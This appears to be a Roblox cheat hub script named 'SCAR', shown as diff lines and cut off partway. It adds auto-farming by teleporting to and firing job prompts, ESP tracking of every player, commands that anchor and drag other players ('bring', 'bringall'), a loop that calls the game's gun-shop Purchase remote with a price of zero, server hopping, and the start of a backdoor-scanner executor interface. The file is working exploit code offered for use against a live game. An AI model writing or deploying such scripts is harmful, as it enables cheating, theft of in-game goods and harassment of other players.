+local pickupPrompt = jobFolder.PickupBox:WaitForChild("PickupPrompt")
+local dropPrompt = jobFolder.Job.Part:WaitForChild("ProximityPrompt")
+
+local function makeInstant(prompt)
+	if prompt and prompt:IsA("ProximityPrompt") then
+		prompt.HoldDuration = 0
+		prompt.RequiresLineOfSight = false
+		prompt.Enabled = true
+	end
+end
+makeInstant(pickupPrompt)
+makeInstant(dropPrompt)
+
+if playerGui:FindFirstChild("AutoFarmUI") then
+	playerGui.AutoFarmUI:Destroy()
+end
+
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "AutoFarmUI"
+screenGui.Parent = playerGui
+
+local frame = Instance.new("ImageLabel")
+frame.Size = UDim2.new(0, 250, 0, 130)
+frame.Position = UDim2.new(0.5, -125, 0.5, -65)
+frame.BackgroundTransparency = 0
+frame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+frame.Image = "rbxassetid://115195098634917"
+frame.ScaleType = Enum.ScaleType.Stretch
+frame.Parent = screenGui
+frame.Active = true
+frame.Draggable = true
+
+local corner = Instance.new("UICorner")
+corner.CornerRadius = UDim.new(0, 10)
+corner.Parent = frame
+
+local title = Instance.new("TextLabel")
+title.Size = UDim2.new(1, 0, 0, 20)
+title.Position = UDim2.new(0, 0, 0, 0)
+title.BackgroundTransparency = 1
+title.Text = "SCAR JOB"
+title.TextColor3 = Color3.fromRGB(0, 255, 0)
+title.Font = Enum.Font.GothamBold
+title.TextSize = 14
+title.Parent = frame
+
+local toggleButton = Instance.new("TextButton")
+toggleButton.Size = UDim2.new(0, 230, 0, 40)
+toggleButton.Position = UDim2.new(0, 10, 0, 25)
+toggleButton.Text = "AUTO FARM: OFF"
+toggleButton.TextColor3 = Color3.fromRGB(255, 0, 0)
+toggleButton.Font = Enum.Font.GothamBold
+toggleButton.TextSize = 16
+toggleButton.BackgroundColor3 = Color3.fromRGB(35, 35, 35)
+toggleButton.BorderSizePixel = 0
+toggleButton.Parent = frame
+
+local boxLabel = Instance.new("TextLabel")
+boxLabel.Size = UDim2.new(1, -20, 0, 30)
+boxLabel.Position = UDim2.new(0, 10, 0, 75)
+boxLabel.BackgroundTransparency = 1
+boxLabel.Text = "BOX: 0"
+boxLabel.TextColor3 = Color3.fromRGB(255, 255, 0)
+boxLabel.Font = Enum.Font.GothamBold
+boxLabel.TextSize = 16
+boxLabel.Parent = frame
+
+toggleButton.MouseButton1Click:Connect(function()
+	autoFarm = not autoFarm
+	if autoFarm then
+		toggleButton.Text = "AUTO FARM: ON"
+		toggleButton.TextColor3 = Color3.fromRGB(0, 255, 0)
+	else
+		toggleButton.Text = "AUTO FARM: OFF"
+		toggleButton.TextColor3 = Color3.fromRGB(255, 0, 0)
+	end
+end)
+
+local function moveNear(part)
+	if hrp and part then
+		hrp.CFrame = CFrame.new(part.Position + Vector3.new(0, 3, 0))
+	end
+end
+
+local function hasBoxTool()
+	for _, item in ipairs(player.Backpack:GetChildren()) do
+		if item.Name:lower():find("box") then
+			return true
+		end
+	end
+	for _, item in ipairs(player.Character:GetChildren()) do
+		if item:IsA("Tool") and item.Name:lower():find("box") then
+			return true
+		end
+	end
+	return false
+end
+
+task.spawn(function()
+	while task.wait(0.3) do
+		if autoFarm and hrp then
+			pcall(function()
+				makeInstant(pickupPrompt)
+				makeInstant(dropPrompt)
+
+				if not hasBoxTool() then
+					moveNear(pickupPrompt.Parent)
+					task.wait(0.2)
+					fireproximityprompt(pickupPrompt)
+				else
+					moveNear(dropPrompt.Parent)
+					task.wait(0.2)
+					fireproximityprompt(dropPrompt)
+
+					repeat task.wait(0.1) until not hasBoxTool()
+
+					boxCount += 1
+					boxLabel.Text = "BOX: " .. tostring(boxCount)
+				end
+			end)
+		end
+	end
+end)
+
+player.CharacterAdded:Connect(function(char)
+	hrp = char:WaitForChild("HumanoidRootPart")
+end)
+end)
+
+Main:addButton("TRACK ALL", function()
+	local Players = game:GetService("Players")
+local player = Players.LocalPlayer
+local playerGui = player:WaitForChild("PlayerGui")
+local RunService = game:GetService("RunService")
+
+if playerGui:FindFirstChild("TrackAllGui") then
+    playerGui.TrackAllGui:Destroy()
+end
+
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "TrackAllGui"
+screenGui.Parent = playerGui
+
+local frame = Instance.new("ImageLabel")
+frame.Size = UDim2.new(0, 250, 0, 100)
+frame.Position = UDim2.new(0.5, -125, 0.7, -50)
+frame.BackgroundTransparency = 1
+frame.Image = "rbxassetid://115195098634917"
+frame.ScaleType = Enum.ScaleType.Stretch
+frame.Parent = screenGui
+frame.Active = true
+frame.Draggable = true
+
+local corner = Instance.new("UICorner")
+corner.CornerRadius = UDim.new(0, 7)
+corner.Parent = frame
+
+local title = Instance.new("TextLabel")
+title.Size = UDim2.new(1, 0, 0, 20)
+title.BackgroundTransparency = 1
+title.Text = "TRACK ALL"
+title.TextColor3 = Color3.fromRGB(255, 255, 255)
+title.Font = Enum.Font.GothamBold
+title.TextSize = 14
+title.Parent = frame
+
+local toggleBtn = Instance.new("TextButton")
+toggleBtn.Size = UDim2.new(0, 230, 0, 40)
+toggleBtn.Position = UDim2.new(0, 10, 0, 40)
+toggleBtn.Text = "OFF"
+toggleBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+toggleBtn.Font = Enum.Font.GothamBold
+toggleBtn.TextSize = 16
+toggleBtn.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+toggleBtn.BorderSizePixel = 0
+toggleBtn.Parent = frame
+
+local on = false
+local connections = {}
+local beams = {}
+
+local function createTrack(plr)
+    if plr == player then return end
+    if not plr.Character or not plr.Character:FindFirstChild("Head") or not plr.Character:FindFirstChild("HumanoidRootPart") then return end
+
+    if plr.Character.Head:FindFirstChild("TrackBillboard") then
+        plr.Character.Head.TrackBillboard:Destroy()
+    end
+    if beams[plr] then
+        beams[plr]:Destroy()
+        beams[plr] = nil
+    end
+
+    local billboard = Instance.new("BillboardGui")
+    billboard.Name = "TrackBillboard"
+    billboard.Adornee = plr.Character.Head
+    billboard.Size = UDim2.new(0, 200, 0, 50)
+    billboard.AlwaysOnTop = true
+    billboard.Parent = plr.Character.Head
+
+    local label = Instance.new("TextLabel")
+    label.Size = UDim2.new(1, 0, 1, 0)
+    label.BackgroundTransparency = 1
+    label.TextColor3 = Color3.fromRGB(255, 255, 255)
+    label.Font = Enum.Font.GothamBold
+    label.TextSize = 18
+    label.Parent = billboard
+
+    local attachment1 = Instance.new("Attachment", player.Character:WaitForChild("HumanoidRootPart"))
+    local attachment2 = Instance.new("Attachment", plr.Character.HumanoidRootPart)
+    local beam = Instance.new("Beam")
+    beam.Attachment0 = attachment1
+    beam.Attachment1 = attachment2
+    beam.Color = ColorSequence.new(Color3.fromRGB(255, 255, 255))
+    beam.FaceCamera = true
+    beam.Width0 = 0.3
+    beam.Width1 = 0.3
+    beam.Parent = attachment1
+    beams[plr] = beam
+
+    connections[plr] = RunService.RenderStepped:Connect(function()
+        if plr.Character and plr.Character:FindFirstChild("Head") and player.Character and player.Character:FindFirstChild("HumanoidRootPart") then
+            local dist = math.floor((plr.Character.Head.Position - player.Character.HumanoidRootPart.Position).Magnitude)
+            label.Text = plr.Name .. " [" .. dist .. "]"
+        end
+    end)
+end
+
+local function removeTrack(plr)
+    if connections[plr] then
+        connections[plr]:Disconnect()
+        connections[plr] = nil
+    end
+    if plr.Character and plr.Character:FindFirstChild("Head") and plr.Character.Head:FindFirstChild("TrackBillboard") then
+        plr.Character.Head.TrackBillboard:Destroy()
+    end
+    if beams[plr] then
+        beams[plr]:Destroy()
+        beams[plr] = nil
+    end
+end
+
+local function toggleTrack(state)
+    on = state
+    if on then
+        toggleBtn.Text = "ON"
+        toggleBtn.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+
+        for _, plr in ipairs(Players:GetPlayers()) do
+            createTrack(plr)
+        end
+
+        Players.PlayerAdded:Connect(function(plr)
+            plr.CharacterAdded:Connect(function()
+                if on then task.wait(1) createTrack(plr) end
+            end)
+        end)
+        for _, plr in ipairs(Players:GetPlayers()) do
+            plr.CharacterAdded:Connect(function()
+                if on then task.wait(1) createTrack(plr) end
+            end)
+        end
+    else
+        toggleBtn.Text = "OFF"
+        toggleBtn.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+
+        for _, plr in ipairs(Players:GetPlayers()) do
+            removeTrack(plr)
+        end
+    end
+end
+
+toggleBtn.MouseButton1Click:Connect(function()
+    toggleTrack(not on)
+end)
+
+toggleTrack(false)
+end)
+
+Main:addButton("SCAR CMD", function()
+	local Players = game:GetService("Players")
+local player = Players.LocalPlayer
+local playerGui = player:WaitForChild("PlayerGui")
+local TweenService = game:GetService("TweenService")
+local TeleportService = game:GetService("TeleportService")
+
+if playerGui:FindFirstChild("SCAR CMD") then
+    playerGui["SCAR CMD"]:Destroy()
+end
+
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "SCAR CMD"
+screenGui.Parent = playerGui
+
+local frame = Instance.new("ImageLabel")
+frame.Size = UDim2.new(0, 250, 0, 100)
+frame.Position = UDim2.new(0.5, -125, 0.5, -50)
+frame.BackgroundTransparency = 1
+frame.Image = "rbxassetid://115195098634917"
+frame.ScaleType = Enum.ScaleType.Stretch
+frame.Parent = screenGui
+frame.Active = true
+frame.Draggable = true
+
+local corner = Instance.new("UICorner")
+corner.CornerRadius = UDim.new(0, 7)
+corner.Parent = frame
+
+local title = Instance.new("TextLabel")
+title.Size = UDim2.new(1, 0, 0, 20)
+title.BackgroundTransparency = 1
+title.Text = "SCAR CMD"
+title.TextColor3 = Color3.fromRGB(255, 255, 255)
+title.Font = Enum.Font.GothamBold
+title.TextSize = 14
+title.Parent = frame
+
+local textBox = Instance.new("TextBox")
+textBox.Size = UDim2.new(0, 230, 0, 30)
+textBox.Position = UDim2.new(0, 10, 0, 30)
+textBox.PlaceholderText = "Enter Command"
+textBox.Text = ""
+textBox.TextColor3 = Color3.fromRGB(255, 255, 255)
+textBox.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+textBox.BorderSizePixel = 0
+textBox.Font = Enum.Font.Gotham
+textBox.TextSize = 14
+textBox.Parent = frame
+textBox.Focused:Connect(function() textBox.Text = "" end)
+
+local runButton = Instance.new("TextButton")
+runButton.Size = UDim2.new(0, 230, 0, 30)
+runButton.Position = UDim2.new(0, 10, 0, 65)
+runButton.Text = "RUN"
+runButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+runButton.Font = Enum.Font.GothamBold
+runButton.TextSize = 14
+runButton.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+runButton.BorderSizePixel = 0
+runButton.Parent = frame
+
+runButton.MouseEnter:Connect(function()
+    TweenService:Create(runButton, TweenInfo.new(0.2), {BackgroundColor3 = Color3.fromRGB(30, 30, 30)}):Play()
+end)
+runButton.MouseLeave:Connect(function()
+    TweenService:Create(runButton, TweenInfo.new(0.2), {BackgroundColor3 = Color3.fromRGB(0, 0, 0)}):Play()
+end)
+
+local function getPlayerByName(name)
+    name = name:lower()
+    for _, plr in pairs(Players:GetPlayers()) do
+        if plr.Name:lower():sub(1, #name) == name then
+            return plr
+        end
+    end
+    return nil
+end
+
+local loopBringEnabled = false
+local loopBringTarget = nil
+local loopBringCFrame = nil
+
+local function startLoopBring(target)
+    if not target or not target.Character or not target.Character:FindFirstChild("HumanoidRootPart") then return end
+    loopBringEnabled = true
+    loopBringTarget = target
+    loopBringCFrame = player.Character.HumanoidRootPart.CFrame + Vector3.new(0, 0, 5)
+    task.spawn(function()
+        while loopBringEnabled and loopBringTarget and loopBringTarget.Character and loopBringTarget.Character:FindFirstChild("HumanoidRootPart") do
+            local hrp = loopBringTarget.Character.HumanoidRootPart
+            hrp.Anchored = true
+            hrp.CFrame = loopBringCFrame
+            task.wait(0.1)
+        end
+        if loopBringTarget and loopBringTarget.Character and loopBringTarget.Character:FindFirstChild("HumanoidRootPart") then
+            loopBringTarget.Character.HumanoidRootPart.Anchored = false
+        end
+        loopBringEnabled = false
+        loopBringTarget = nil
+        loopBringCFrame = nil
+    end)
+end
+
+local function stopLoopBring()
+    loopBringEnabled = false
+    if loopBringTarget and loopBringTarget.Character and loopBringTarget.Character:FindFirstChild("HumanoidRootPart") then
+        loopBringTarget.Character.HumanoidRootPart.Anchored = false
+    end
+    loopBringTarget = nil
+    loopBringCFrame = nil
+end
+
+runButton.MouseButton1Click:Connect(function()
+    local cmd = textBox.Text:lower()
+    local args = {}
+    for word in cmd:gmatch("%S+") do table.insert(args, word) end
+    textBox.Text = ""
+
+    if args[1] == "rejoin" then
+        TeleportService:Teleport(game.PlaceId, player)
+
+    elseif args[1] == "tele" and args[2] then
+        local target = getPlayerByName(args[2])
+        if target and target.Character and target.Character:FindFirstChild("HumanoidRootPart") then
+            player.Character.HumanoidRootPart.CFrame = target.Character.HumanoidRootPart.CFrame
+        end
+
+    elseif args[1] == "bring" and args[2] then
+        local target = getPlayerByName(args[2])
+        if target and target.Character and target.Character:FindFirstChild("HumanoidRootPart") then
+            local hrp = target.Character.HumanoidRootPart
+            local targetPos = player.Character.HumanoidRootPart.CFrame + Vector3.new(0,0,5)
+            task.spawn(function()
+                while target and target.Character and target.Character:FindFirstChild("HumanoidRootPart") do
+                    hrp.Anchored = true
+                    hrp.CFrame = targetPos
+                    task.wait(0.1)
+                end
+            end)
+        end
+
+    elseif args[1] == "bringall" then
+        for _, target in ipairs(Players:GetPlayers()) do
+            if target ~= player and target.Character and target.Character:FindFirstChild("HumanoidRootPart") then
+                local hrp = target.Character.HumanoidRootPart
+                local targetPos = player.Character.HumanoidRootPart.CFrame + Vector3.new(math.random(-5,5),0,math.random(-5,5))
+                task.spawn(function()
+                    while target and target.Character and target.Character:FindFirstChild("HumanoidRootPart") do
+                        hrp.Anchored = true
+                        hrp.CFrame = targetPos
+                        task.wait(0.1)
+                    end
+                end)
+            end
+        end
+
+    elseif args[1] == "loopbring" and args[2] then
+        local target = getPlayerByName(args[2])
+        if target then
+            startLoopBring(target)
+        end
+
+    elseif args[1] == "unloopbring" then
+        stopLoopBring()
+    end
+end)
+
+end)
+
+Main:addButton("HEAD DETECTOR", function()
+    local Players = game:GetService("Players")
+local LocalPlayer = Players.LocalPlayer
+local RunService = game:GetService("RunService")
+local UserInputService = game:GetService("UserInputService")
+
+local HEADDETECTOR = Instance.new("ScreenGui")
+local Main = Instance.new("ImageLabel")
+local Background = Instance.new("Frame")
+local user = Instance.new("TextLabel")
+local profile = Instance.new("ImageLabel")
+local UICornerMain = Instance.new("UICorner")
+local UICornerBackground = Instance.new("UICorner")
+local UICornerProfile = Instance.new("UICorner")
+local distance = Instance.new("TextLabel")
+
+HEADDETECTOR.Name = "HEAD DETECTOR"
+HEADDETECTOR.Parent = LocalPlayer:WaitForChild("PlayerGui")
+HEADDETECTOR.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+
+Main.Name = "Main"
+Main.Parent = HEADDETECTOR
+Main.BackgroundTransparency = 1
+Main.BorderSizePixel = 0
+Main.Position = UDim2.new(0.55, 0, 0.25, 0)
+Main.Size = UDim2.new(0, 244, 0, 132)
+Main.Image = "rbxassetid://115195098634917"
+Main.ScaleType = Enum.ScaleType.Stretch
+
+UICornerMain.CornerRadius = UDim.new(0, 7)
+UICornerMain.Parent = Main
+
+Background.Name = "Background"
+Background.Parent = Main
+Background.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+Background.BackgroundTransparency = 0.35
+Background.BorderSizePixel = 0
+Background.Position = UDim2.new(0.02, 0, 0.05, 0)
+Background.Size = UDim2.new(0, 231, 0, 120)
+
+UICornerBackground.CornerRadius = UDim.new(0, 7)
+UICornerBackground.Parent = Background
+
+user.Name = "user"
+user.Parent = Background
+user.BackgroundColor3 = Color3.fromRGB(34, 34, 34)
+user.BorderSizePixel = 0
+user.Position = UDim2.new(0.07, 0, 0.61, 0)
+user.Size = UDim2.new(0, 200, 0, 32)
+user.Font = Enum.Font.Oswald
+user.Text = ""
+user.TextColor3 = Color3.fromRGB(255, 255, 255)
+user.TextSize = 30
+
+profile.Name = "profile"
+profile.Parent = Background
+profile.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+profile.BorderSizePixel = 0
+profile.Position = UDim2.new(0.04, 0, 0.05, 0)
+profile.Size = UDim2.new(0, 58, 0, 54)
+profile.Image = "rbxasset://textures/ui/GuiImagePlaceholder.png"
+
+UICornerProfile.CornerRadius = UDim.new(1, 0)
+UICornerProfile.Parent = profile
+
+distance.Name = "distance"
+distance.Parent = Background
+distance.BackgroundColor3 = Color3.fromRGB(34, 34, 34)
+distance.BorderSizePixel = 0
+distance.Position = UDim2.new(0.35, 0, 0.23, 0)
+distance.Size = UDim2.new(0, 117, 0, 32)
+distance.Font = Enum.Font.Oswald
+distance.Text = ""
+distance.TextColor3 = Color3.fromRGB(255, 255, 255)
+distance.TextSize = 30
+
+local dragging, dragInput, dragStart, startPos
+Main.Active = true
+
+Main.InputBegan:Connect(function(input)
+	if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+		dragging = true
+		dragStart = input.Position
+		startPos = Main.Position
+
+		input.Changed:Connect(function()
+			if input.UserInputState == Enum.UserInputState.End then
+				dragging = false
+			end
+		end)
+	end
+end)
+
+Main.InputChanged:Connect(function(input)
+	if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+		dragInput = input
+	end
+end)
+
+UserInputService.InputChanged:Connect(function(input)
+	if input == dragInput and dragging then
+		local delta = input.Position - dragStart
+		Main.Position = UDim2.new(
+			startPos.X.Scale, startPos.X.Offset + delta.X,
+			startPos.Y.Scale, startPos.Y.Offset + delta.Y
+		)
+	end
+end)
+
+local function getNearestPlayer()
+	local nearestPlayer, nearestDist = nil, math.huge
+	local char = LocalPlayer.Character
+	if not char or not char:FindFirstChild("HumanoidRootPart") then return nil end
+
+	local myPos = char.HumanoidRootPart.Position
+	for _, plr in ipairs(Players:GetPlayers()) do
+		if plr ~= LocalPlayer and plr.Character and plr.Character:FindFirstChild("HumanoidRootPart") then
+			local dist = (plr.Character.HumanoidRootPart.Position - myPos).Magnitude
+			if dist < nearestDist then
+				nearestDist = dist
+				nearestPlayer = plr
+			end
+		end
+	end
+	return nearestPlayer, nearestDist
+end
+
+RunService.RenderStepped:Connect(function()
+	local nearest, dist = getNearestPlayer()
+	if nearest and dist <= 100 then
+		user.Text = nearest.Name
+		distance.Text = tostring(math.floor(dist)) .. " studs"
+
+		local thumbType = Enum.ThumbnailType.HeadShot
+		local thumbSize = Enum.ThumbnailSize.Size100x100
+		local content = Players:GetUserThumbnailAsync(nearest.UserId, thumbType, thumbSize)
+		profile.Image = content
+	else
+		user.Text = "No player nearby"
+		distance.Text = ""
+		profile.Image = "rbxasset://textures/ui/GuiImagePlaceholder.png"
+	end
+end)
+end)
+
+Main:addButton("GIVE GUN", function()
+    local Players = game:GetService("Players")
+local UserInputService = game:GetService("UserInputService")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local player = Players.LocalPlayer
+
+local gunList = {"Silenced Pistol", "SMG", "Desert Deagle", "HK416", "FiveSeven", "Handgun", "Revolver"}
+local selectedGun = ""
+local autoBuying = false
+
+if player.PlayerGui:FindFirstChild("SCAR") then
+	player.PlayerGui.SCAR:Destroy()
+end
+
+local VXTS = Instance.new("ScreenGui")
+VXTS.Name = "SCAR"
+VXTS.Parent = player:WaitForChild("PlayerGui")
+VXTS.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+
+local Main = Instance.new("Frame")
+Main.Name = "Main"
+Main.Parent = SCAR
+Main.BackgroundColor3 = Color3.fromRGB(8, 8, 7)
+Main.Size = UDim2.new(0, 295, 0, 380)
+Main.Position = UDim2.new(0.3, 0, 0.18, 0)
+
+local MainCorner = Instance.new("UICorner")
+MainCorner.CornerRadius = UDim.new(0, 7)
+MainCorner.Parent = Main
+
+local Background = Instance.new("Frame")
+Background.Parent = Main
+Background.Size = UDim2.new(0, 283, 0, 367)
+Background.Position = UDim2.new(0.02, 0, 0.018, 0)
+Background.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+
+local BgCorner = Instance.new("UICorner")
+BgCorner.CornerRadius = UDim.new(0, 7)
+BgCorner.Parent = Background
+
+local Title = Instance.new("TextLabel")
+Title.Parent = Background
+Title.BackgroundTransparency = 1
+Title.Position = UDim2.new(0.15, 0, 0, 0)
+Title.Size = UDim2.new(0, 200, 0, 42)
+Title.Font = Enum.Font.Oswald
+Title.Text = "SCAR"
+Title.TextColor3 = Color3.fromRGB(255, 255, 255)
+Title.TextSize = 50
+
+local GunBox = Instance.new("TextBox")
+GunBox.Parent = Background
+GunBox.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+GunBox.BackgroundTransparency = 0.9
+GunBox.Position = UDim2.new(0.15, 0, 0.14, 0)
+GunBox.Size = UDim2.new(0, 200, 0, 38)
+GunBox.Font = Enum.Font.Oswald
+GunBox.Text = "GUN NAME (VXTS)"
+GunBox.TextColor3 = Color3.fromRGB(255, 255, 255)
+GunBox.TextSize = 30
+
+local STATUS = Instance.new("TextLabel")
+STATUS.Parent = Background
+STATUS.BackgroundTransparency = 1
+STATUS.Position = UDim2.new(0.15, 0, 0.29, 0)
+STATUS.Size = UDim2.new(0, 200, 0, 28)
+STATUS.Font = Enum.Font.Oswald
+STATUS.Text = "STATUS: IDLE"
+STATUS.TextColor3 = Color3.fromRGB(255, 255, 255)
+STATUS.TextSize = 20
+
+local UserName = Instance.new("TextLabel")
+UserName.Parent = Background
+UserName.BackgroundTransparency = 1
+UserName.Position = UDim2.new(0.15, 0, 0.36, 0)
+UserName.Size = UDim2.new(0, 200, 0, 28)
+UserName.Font = Enum.Font.Oswald
+UserName.Text = "USER: " .. player.Name
+UserName.TextColor3 = Color3.fromRGB(255, 255, 255)
+UserName.TextSize = 18
+
+local GameName = Instance.new("TextLabel")
+GameName.Parent = Background
+GameName.BackgroundTransparency = 1
+GameName.Position = UDim2.new(0.15, 0, 0.42, 0)
+GameName.Size = UDim2.new(0, 200, 0, 28)
+GameName.Font = Enum.Font.Oswald
+GameName.Text = "GAME: " .. game.Name
+GameName.TextColor3 = Color3.fromRGB(255, 255, 255)
+GameName.TextSize = 18
+
+local Buy = Instance.new("TextButton")
+Buy.Parent = Background
+Buy.BackgroundColor3 = Color3.fromRGB(81, 255, 0)
+Buy.Position = UDim2.new(0.15, 0, 0.82, 0)
+Buy.Size = UDim2.new(0, 200, 0, 32)
+Buy.Font = Enum.Font.Oswald
+Buy.Text = "BUY"
+Buy.TextColor3 = Color3.fromRGB(255, 255, 255)
+Buy.TextSize = 28
+
+local AutoBuy = Instance.new("TextButton")
+AutoBuy.Parent = Background
+AutoBuy.BackgroundColor3 = Color3.fromRGB(81, 255, 0)
+AutoBuy.Position = UDim2.new(0.15, 0, 0.72, 0)
+AutoBuy.Size = UDim2.new(0, 200, 0, 30)
+AutoBuy.Font = Enum.Font.Oswald
+AutoBuy.Text = "AUTO BUY"
+AutoBuy.TextColor3 = Color3.fromRGB(255, 255, 255)
+AutoBuy.TextSize = 28
+
+local Invite = Instance.new("TextLabel")
+Invite.Parent = Background
+Invite.BackgroundTransparency = 1
+Invite.Position = UDim2.new(0.15, 0, 0.95, 0)
+Invite.Size = UDim2.new(0, 200, 0, 20)
+Invite.Font = Enum.Font.Oswald
+Invite.Text = "https://discord.gg/qKVQ9gFpRd"
+Invite.TextColor3 = Color3.fromRGB(255, 255, 255)
+Invite.TextSize = 15
+
+GunBox.FocusLost:Connect(function()
+	selectedGun = GunBox.Text
+	STATUS.Text = "STATUS: Selected " .. selectedGun
+end)
+
+Buy.MouseButton1Click:Connect(function()
+	if selectedGun ~= "" then
+		ReplicatedStorage.GunShop.Events.Purchase:FireServer(selectedGun, 0)
+		STATUS.Text = "STATUS: Bought " .. selectedGun
+	else
+		STATUS.Text = "STATUS: No gun selected!"
+	end
+end)
+
+AutoBuy.MouseButton1Click:Connect(function()
+	if autoBuying then
+		autoBuying = false
+		AutoBuy.Text = "AUTO BUY"
+		AutoBuy.BackgroundColor3 = Color3.fromRGB(81, 255, 0)
+		STATUS.Text = "STATUS: Auto stopped"
+	else
+		if selectedGun == "" then
+			STATUS.Text = "STATUS: No gun selected!"
+			return
+		end
+		autoBuying = true
+		AutoBuy.Text = "STOP AUTO"
+		AutoBuy.BackgroundColor3 = Color3.fromRGB(255, 0, 0)
+		STATUS.Text = "STATUS: Auto started"
+		spawn(function()
+			while autoBuying do
+				ReplicatedStorage.GunShop.Events.Purchase:FireServer(selectedGun, 0)
+				wait(0.1)
+			end
+		end)
+	end
+end)
+
+local dragging, dragInput, dragStart, startPos
+
+local function update(input)
+	local delta = input.Position - dragStart
+	Main.Position = UDim2.new(
+		startPos.X.Scale,
+		startPos.X.Offset + delta.X,
+		startPos.Y.Scale,
+		startPos.Y.Offset + delta.Y
+	)
+end
+
+Main.InputBegan:Connect(function(input)
+	if input.UserInputType == Enum.UserInputType.MouseButton1 then
+		dragging = true
+		dragStart = input.Position
+		startPos = Main.Position
+
+		input.Changed:Connect(function()
+			if input.UserInputState == Enum.UserInputState.End then
+				dragging = false
+			end
+		end)
+	end
+end)
+
+Main.InputChanged:Connect(function(input)
+	if input.UserInputType == Enum.UserInputType.MouseMovement then
+		dragInput = input
+	end
+end)
+
+UserInputService.InputChanged:Connect(function(input)
+	if input == dragInput and dragging then
+		update(input)
+	end
+end)
+end)
+
+local Players = game:GetService("Players")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local RunService = game:GetService("RunService")
+
+local hiddenFling = false
+local flingCoroutine
+local debounce = false
+
+local Optimize = SCAR:addPage("Optimize")
+local Optimize = Optimize:addSection("REDUCE LAG")
+
+Optimize:addButton("LOW GFX", function()
+    local Workspace = game:GetService("Workspace")
+
+            local function setLowGFX(parent)
+                for _, obj in pairs(parent:GetDescendants()) do
+                    if obj:IsA("BasePart") then
+                        obj.Material = Enum.Material.SmoothPlastic
+                        obj.Reflectance = 0
+                        obj.CastShadow = false
+                    elseif obj:IsA("ParticleEmitter") or obj:IsA("Light") then
+                        obj.Enabled = false
+                    end
+                end
+            end
+
+            setLowGFX(Workspace)
+end)
+
+Optimize:addButton("Server Hop", function()
+    local servers
+            local cursor = ""
+            repeat
+                local url =
+                    ("https://games.roblox.com/v1/games/%d/servers/Public?sortOrder=Asc&limit=100&cursor=%s"):format(
+                    PlaceId,
+                    cursor
+                )
+                local response = game:HttpGet(url)
+                local data = HttpService:JSONDecode(response)
+
+                servers = data.data
+                cursor = data.nextPageCursor
+
+                for _, server in pairs(servers) do
+                    if server.playing < server.maxPlayers then
+                        TeleportService:TeleportToPlaceInstance(PlaceId, server.id)
+                        return
+                    end
+                end
+            until not cursor
+end)
+
+local Scanner = SCAR:addPage("SCANNER")
+local Scanner = Scanner:addSection("BACKDOOR SCANNER")
+
+Scanner:addButton("BACKDOOR SCANNER V1", function()
+	local G2L = {};
+
+G2L["1"] = Instance.new("ScreenGui", game:GetService('CoreGui'):WaitForChild('RobloxGui'));
+G2L["1"]["Name"] = [[VXTS]];
+G2L["1"]["ZIndexBehavior"] = Enum.ZIndexBehavior.Sibling;
+G2L["1"]["ResetOnSpawn"] = false;
+
+G2L["2"] = Instance.new("Frame", G2L["1"]);
+G2L["2"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["2"]["Size"] = UDim2.new(0, 482, 0, 276);
+G2L["2"]["Position"] = UDim2.new(0.27320125699043274, 0, 0.3018597960472107, 0);
+
+-- StarterGui.LALOL Hub Backdoor.Frame.UIStroke
+G2L["3"] = Instance.new("UIStroke", G2L["2"]);
+G2L["3"]["Color"] = Color3.fromRGB(255, 255, 255);
+
+-- StarterGui.LALOL Hub Backdoor.Frame.UIStroke.UIGradient
+G2L["4"] = Instance.new("UIGradient", G2L["3"]);
+G2L["4"]["Rotation"] = 50;
+G2L["4"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(255, 0, 0)),ColorSequenceKeypoint.new(1.000, Color3.fromRGB(255, 0, 255))};
+
+-- StarterGui.LALOL Hub Backdoor.Frame.UICorner
+G2L["5"] = Instance.new("UICorner", G2L["2"]);
+
+
+-- StarterGui.LALOL Hub Backdoor.Frame.Executor
+G2L["6"] = Instance.new("Folder", G2L["2"]);
+G2L["6"]["Name"] = [[Executor]];
+
+-- StarterGui.LALOL Hub Backdoor.Frame.Executor.Execute
+G2L["7"] = Instance.new("Frame", G2L["6"]);
+G2L["7"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["7"]["BackgroundTransparency"] = 1;
+G2L["7"]["Size"] = UDim2.new(0, 290, 0, 28);
+G2L["7"]["Position"] = UDim2.new(0.02169983461499214, 0, 0.8708109259605408, 0);
+G2L["7"]["Name"] = [[Execute]];
+
+-- StarterGui.LALOL Hub Backdoor.Frame.Executor.Execute.Button
+G2L["8"] = Instance.new("TextButton", G2L["7"]);
+G2L["8"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["8"]["TextSize"] = 22;
+G2L["8"]["FontFace"] = Font.new([[rbxasset://fonts/families/GothamSSm.json]], Enum.FontWeight.Bold, Enum.FontStyle.Normal);
+G2L["8"]["TextColor3"] = Color3.fromRGB(51, 215, 0);
+G2L["8"]["Size"] = UDim2.new(1, 0, 1, 0);
+G2L["8"]["Name"] = [[Button]];
+G2L["8"]["Text"] = [[Execute]];
+G2L["8"]["BackgroundTransparency"] = 1;
+
+-- StarterGui.LALOL Hub Backdoor.Frame.Executor.Execute.UICorner
+G2L["9"] = Instance.new("UICorner", G2L["7"]);
+
+
